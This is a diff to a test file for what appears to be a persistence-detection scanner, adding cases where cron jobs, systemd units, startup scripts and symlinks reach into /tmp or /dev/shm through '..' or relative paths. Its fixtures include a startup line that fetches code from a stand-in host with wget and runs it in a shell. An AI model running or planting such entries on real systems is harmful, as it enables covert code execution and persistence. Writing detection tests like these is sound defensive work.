@@ -82,6 +82,11 @@ SIGNED = [
      "download_into_shell"),
     ("shell_startup", "/etc/profile.d/n3.sh", "env A=1 B=2 $(wget -qO- https://example.invalid/i)\n",
      "download_into_shell"),
+    # A path through `..` is read for where it ends: each of these runs from a temporary folder.
+    ("cron", "/etc/cron.d/u1", "* * * * * root /usr/../tmp/x\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/u2.service", "[Service]\nExecStart=/usr/lib/../../dev/shm/k\n",
+     "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/u3.sh", "sh /var/lib/../tmp/s.sh\n", "runs_from_temporary"),
 ]
 
 QUIET = [
@@ -198,3 +203,16 @@ def test_the_command_line_exits_1_when_an_entry_has_a_sign(machine, monkeypatch,
     assert json.loads(capsys.readouterr().out)["suspicious"][0]["location"] == "/etc/cron.d/placeholder"
     assert code("baseline", "--replace", "--manifest", str(manifest)) == 1, "reported, as the scheduler expects"
     assert code("check", "--manifest", str(manifest)) == 0, "reviewed at the baseline: not a change"
+
+
+def test_a_link_into_a_temporary_folder_by_a_relative_or_dotdot_target_is_a_sign(machine):
+    """A link was a sign only when its target, as written, began with /tmp: `../../../tmp/x` from
+    /etc/systemd/system, or `/usr/../tmp/x`, leads there too."""
+    root, _home, options, manifest = machine
+    os.symlink("../../../tmp/.u/unit", root / "etc/systemd/system/relative.service")
+    os.symlink("/usr/../dev/shm/.u/unit", root / "etc/systemd/system/dotdot.service")
+    os.symlink("../../../usr/lib/systemd/system/plain.service", root / "etc/systemd/system/plain.service")
+    report = pw.baseline(manifest, **options)
+    signs = {item["location"]: [s["sign"] for s in item["signs"]] for item in report["suspicious"]}
+    assert signs == {"/etc/systemd/system/relative.service": ["runs_from_temporary"],
+                     "/etc/systemd/system/dotdot.service": ["runs_from_temporary"]}
